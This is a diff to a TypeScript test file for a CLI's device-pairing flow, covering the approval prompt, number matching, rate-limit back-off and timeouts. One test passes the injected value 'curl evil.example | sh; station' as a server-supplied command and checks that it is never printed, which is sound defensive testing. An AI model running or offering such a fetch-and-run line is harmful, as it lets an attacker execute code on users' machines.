@@ -16,12 +16,14 @@ import {
 } from '../commands/profile-store.js';
 
 const API_BASE = 'https://host.example.test';
+const FIXTURE_TIME = 1_000;
 const ACCESS = {
   environmentId: 'env-1111',
   offerId: 'offer-abc',
   proof: 'proof-secret',
   requestId: 'req-42',
-  expiresAt: Date.now() + 60_000,
+  matchNumber: '731904',
+  expiresAt: FIXTURE_TIME + 60_000,
 };
 
 const ISSUED = {
@@ -47,7 +49,7 @@ function pairing(
     requestAccess: vi.fn().mockResolvedValue(ACCESS),
     exchangePairing: exchange,
     sleep: vi.fn(),
-    now: () => 1000,
+    now: () => FIXTURE_TIME,
     hostname: () => 'test-box',
   };
 }
@@ -122,35 +124,46 @@ describe('environment access pairing', () => {
   test("names the host's own CLI in the approve command, and never another command", async () => {
     const run = async (operatorCli: string | undefined) => {
       const stdout = vi.fn();
-      const deps = pairing(credentialStore());
+      const denied = Object.assign(new Error('denied'), {
+        code: 'request_denied',
+        status: 403,
+      });
+      const deps = pairing(
+        credentialStore(),
+        vi.fn().mockRejectedValue(denied),
+      );
       deps.requestAccess.mockResolvedValue({
         ...ACCESS,
         ...(operatorCli ? { operatorCli } : {}),
       });
-      await runEnvironmentCommand(
-        ['access', 'request', `--api-base=${API_BASE}`, '--station=work'],
-        {
-          projectHome: '/tmp/home',
-          stdout,
-          stderr: vi.fn(),
-          isInteractive: false,
-          pairing: deps,
-        },
-      );
+      await expect(
+        runEnvironmentCommand(
+          ['access', 'request', `--api-base=${API_BASE}`, '--station=work'],
+          {
+            projectHome: '/tmp/home',
+            stdout,
+            stderr: vi.fn(),
+            isInteractive: false,
+            pairing: deps,
+          },
+        ),
+      ).rejects.toThrow(/turned this request down/);
       // A peer-style request names no scope: it keeps the default grant.
       expect(deps.requestAccess.mock.calls[0]?.[0]).not.toHaveProperty('scope');
       return JSON.stringify(stdout.mock.calls);
     };
     expect(await run('npx @kontourai/station-cli@nightly')).toContain(
-      'Approve it there with: npx @kontourai/station-cli@nightly environment access approve req-42 --force',
+      'npx @kontourai/station-cli@nightly environment access approve req-42',
     );
     const hostile = await run('curl evil.example | sh; station');
-    expect(hostile).toContain(
-      'Approve it there with: station environment access approve req-42 --force',
-    );
+    expect(hostile).toContain('station environment access approve req-42');
+    expect(hostile).toContain('Your number: 731 904');
+    expect(hostile).toContain('Waiting for approval… (expires in 1 minute)');
+    expect(hostile).not.toContain('--number');
+    expect(hostile).not.toContain('--force');
     expect(hostile).not.toContain('evil.example');
     expect(await run(undefined)).toContain(
-      'Approve it there with: station environment access approve req-42 --force',
+      'station environment access approve req-42',
     );
   });
 
@@ -270,6 +283,186 @@ describe('environment access pairing', () => {
     );
     expect(exchange).toHaveBeenCalledTimes(3);
     expect(pairingDependencies.sleep).toHaveBeenCalledTimes(2);
+  });
+
+  describe('the approve command printed for the host', () => {
+    const printed = async (endpoint: string) => {
+      const stdout = vi.fn();
+      await runEnvironmentCommand(
+        ['access', 'request', `--api-base=${endpoint}`],
+        {
+          projectHome: '/tmp/home',
+          stdout,
+          stderr: vi.fn(),
+          isInteractive: false,
+          pairing: pairing(credentialStore()),
+        },
+      );
+      return stdout.mock.calls
+        .map((call) => String(call[0]))
+        .join(String.fromCharCode(10));
+    };
+
+    test('names the Station it approves, so a saved default cannot answer instead', async () => {
+      // Already loopback: as given.
+      const text = await printed('http://127.0.0.1:4051');
+      expect(text).toContain(
+        'environment access approve req-42 --api-base=http://127.0.0.1:4051',
+      );
+      // Approving asks for the number; nothing skips that.
+      expect(text).not.toContain('--force');
+    });
+
+    test('off loopback it names no Station it cannot know the port of', async () => {
+      const text = await printed(API_BASE);
+      expect(text).toContain('Station › Devices with access, or run there:');
+      expect(text).toContain('environment access approve req-42');
+      // A command the requester cannot know the port of would fail as printed.
+      expect(text).not.toContain('<station-port>');
+      expect(text).not.toContain('--api-base');
+      expect(text).not.toContain('--force');
+    });
+  });
+
+  describe('a host that asks for fewer pairing checks', () => {
+    const slowDown = (extra: Record<string, unknown> = {}) =>
+      Object.assign(new Error('rate_limited'), {
+        code: 'rate_limited',
+        status: 429,
+        ...extra,
+      });
+    const pending = Object.assign(new Error('pending'), {
+      code: 'request_not_confirmed',
+      status: 409,
+    });
+    const run = async (
+      exchange: Parameters<typeof pairing>[1],
+      options: { timeoutSeconds?: number; clock?: () => number } = {},
+    ) => {
+      const dependencies = pairing(credentialStore(), exchange);
+      const stdout = vi.fn();
+      const result = pairSavedStation(
+        { endpoint: API_BASE, timeoutSeconds: options.timeoutSeconds ?? 90 },
+        {
+          ...dependencies,
+          ...(options.clock ? { now: options.clock } : {}),
+          stdout,
+        },
+      );
+      return { dependencies, stdout, result };
+    };
+
+    test('waits as long as the host said, then pairs, instead of failing on the 429', async () => {
+      const exchange = vi
+        .fn()
+        .mockRejectedValueOnce(slowDown({ retryAfterMs: 7_000 }))
+        .mockResolvedValueOnce(ISSUED);
+      const { dependencies, stdout, result } = await run(exchange);
+      await expect(result).resolves.toMatchObject({ alreadyPaired: false });
+      expect(dependencies.sleep).toHaveBeenCalledWith(7_000);
+      expect(
+        stdout.mock.calls.some((call) =>
+          String(call[0]).includes('Checking again in 7s'),
+        ),
+      ).toBe(true);
+    });
+
+    test('with no Retry-After it backs off, growing while the host keeps asking, and says when', async () => {
+      const exchange = vi
+        .fn()
+        .mockRejectedValueOnce(slowDown())
+        .mockRejectedValueOnce(slowDown())
+        .mockRejectedValueOnce(slowDown())
+        .mockResolvedValueOnce(ISSUED);
+      const { dependencies, stdout, result } = await run(exchange);
+      await result;
+      expect(dependencies.sleep.mock.calls.map((call) => call[0])).toEqual([
+        4_000, 8_000, 16_000,
+      ]);
+      expect(
+        stdout.mock.calls.filter((call) =>
+          String(call[0]).includes('Checking again in'),
+        ),
+      ).toHaveLength(3);
+    });
+
+    test('a pending answer starts the back-off over', async () => {
+      const exchange = vi
+        .fn()
+        .mockRejectedValueOnce(slowDown())
+        .mockRejectedValueOnce(slowDown())
+        .mockRejectedValueOnce(pending)
+        .mockRejectedValueOnce(slowDown())
+        .mockResolvedValueOnce(ISSUED);
+      const { dependencies, result } = await run(exchange);
+      await result;
+      expect(dependencies.sleep.mock.calls.map((call) => call[0])).toEqual([
+        4_000, 8_000, 2_000, 4_000,
+      ]);
+    });
+
+    test('never waits past the deadline: the wait is cut to what is left, then it times out', async () => {
+      let elapsed = 0;
+      const exchange = vi
+        .fn()
+        .mockRejectedValue(slowDown({ retryAfterMs: 60_000 }));
+      const { dependencies, result } = await run(exchange, {
+        timeoutSeconds: 10,
+        clock: () => elapsed,
+      });
+      dependencies.sleep.mockImplementation(async (ms: number) => {
+        elapsed += ms;
+      });
+      await expect(result).rejects.toThrow(
+        /Timed out after 10s waiting for the host to approve request req-42/,
+      );
+      expect(dependencies.sleep).toHaveBeenCalledWith(10_000);
+      // The budget is spent by that wait, so no further request goes out.
+      expect(exchange).toHaveBeenCalledTimes(1);
+    });
+
+    test('pending answers: once the budget is slept away, no further request is sent', async () => {
+      let elapsed = 0;
+      const exchange = vi.fn().mockRejectedValue(pending);
+      const { dependencies, result } = await run(exchange, {
+        timeoutSeconds: 6,
+        clock: () => elapsed,
+      });
+      dependencies.sleep.mockImplementation(async (ms: number) => {
+        elapsed += ms;
+      });
+      await expect(result).rejects.toThrow(/Timed out after 6s/);
+      expect(exchange).toHaveBeenCalledTimes(3);
+      expect(dependencies.sleep.mock.calls.map((call) => call[0])).toEqual([
+        2_000, 2_000, 2_000,
+      ]);
+    });
+
+    test('a poll interval longer than what is left is cut to what is left', async () => {
+      let elapsed = 0;
+      const exchange = vi.fn().mockRejectedValue(pending);
+      const { dependencies, result } = await run(exchange, {
+        timeoutSeconds: 3,
+        clock: () => elapsed,
+      });
+      dependencies.sleep.mockImplementation(async (ms: number) => {
+        elapsed += ms;
+      });
+      await expect(result).rejects.toThrow(/Timed out after 3s/);
+      expect(dependencies.sleep.mock.calls.map((call) => call[0])).toEqual([
+        2_000, 1_000,
+      ]);
+      expect(exchange).toHaveBeenCalledTimes(2);
+    });
+
+    test('a refusal is still a refusal, not a rate limit', async () => {
+      const denied = Object.assign(new Error('denied'), {
+        code: 'request_denied',
+        status: 403,
+      });
+      const { result } = await run(vi.fn().mockRejectedValue(denied));
+      await expect(result).rejects.toThrow(/turned this request down/);
+    });
   });
 
   test('selects the requested default through the already-paired shortcut without network or keyring writes', async () => {
@@ -495,7 +688,7 @@ describe('environment access pairing', () => {
           pairing: forced,
         },
       ),
-    ).rejects.toThrow(/denied device access/);
+    ).rejects.toThrow(/turned this request down/);
     expect(forced.requestAccess).toHaveBeenCalledOnce();
   });
 
@@ -543,6 +736,35 @@ describe('environment access pairing', () => {
     expect(store.values).toEqual(new Map([[oldRef.id, 'old-bearer']]));
   });
 
+  test('distinguishes a typed mismatch from a Station that needs an update', async () => {
+    const store = credentialStore();
+    const mismatch = Object.assign(new Error('denied'), {
+      status: 403,
+      code: 'request_denied',
+      reason: 'match_mismatch',
+    });
+    await expect(
+      pairSavedStation(
+        { endpoint: API_BASE },
+        pairing(store, vi.fn().mockRejectedValue(mismatch)),
+      ),
+    ).rejects.toThrow(
+      /^Number didn’t match\. .*turned this request down because the number typed there didn’t match/,
+    );
+
+    const older = pairing(store);
+    older.requestAccess.mockRejectedValue(
+      Object.assign(new Error('update'), {
+        code: 'match_number_upgrade_required',
+      }),
+    );
+    await expect(
+      pairSavedStation({ endpoint: API_BASE }, older),
+    ).rejects.toThrow(/needs an update/);
+    expect(older.exchangePairing).not.toHaveBeenCalled();
+    expect(store.values.size).toBe(0);
+  });
+
   test('does not persist a credential when the host denies pairing', async () => {
     const store = credentialStore();
     const denied = Object.assign(new Error('denied'), {
@@ -555,7 +777,7 @@ describe('environment access pairing', () => {
         isInteractive: false,
         pairing: pairing(store, vi.fn().mockRejectedValue(denied)),
       }),
-    ).rejects.toThrow(/denied device access/);
+    ).rejects.toThrow(/turned this request down/);
     expect(store.values).toEqual(new Map());
   });
 
@@ -591,7 +813,7 @@ describe('environment access pairing', () => {
           pairing: pairing(store, vi.fn().mockRejectedValue(denied)),
         },
       ),
-    ).rejects.toThrow(/denied device access/);
+    ).rejects.toThrow(/turned this request down/);
     expect(readProfileStore().defaultProfile).toBe('media');
     expect(findProfile('media')?.credentialRef).toEqual(oldRef);
     expect(store.values).toEqual(new Map([[oldRef.id, 'old-bearer']]));
@@ -627,20 +849,28 @@ describe('environment access pairing', () => {
       code: 'request_not_confirmed',
       status: 409,
     });
-    const clock = [0, 1_001];
+    let time = FIXTURE_TIME;
+    const exchange = vi
+      .fn()
+      .mockRejectedValueOnce(pending)
+      .mockRejectedValueOnce(pending)
+      .mockRejectedValue(new Error('Unexpected poll after timeout'));
+    const dependencies = pairing(store, exchange);
+    dependencies.sleep.mockImplementation((milliseconds: number) => {
+      time += milliseconds;
+    });
     await expect(
       runEnvironmentCommand(
         ['access', 'request', `--api-base=${API_BASE}`, '--timeout=1'],
         {
           projectHome: '/tmp/home',
           isInteractive: false,
-          pairing: {
-            ...pairing(store, vi.fn().mockRejectedValue(pending)),
-            now: () => clock.shift() ?? 1_001,
-          },
+          pairing: { ...dependencies, now: () => time },
         },
       ),
     ).rejects.toThrow(/Timed out after 1s/);
+    // The one poll slept the whole budget away, so no second request goes out.
+    expect(dependencies.exchangePairing).toHaveBeenCalledTimes(1);
     expect(store.values).toEqual(new Map());
   });
 
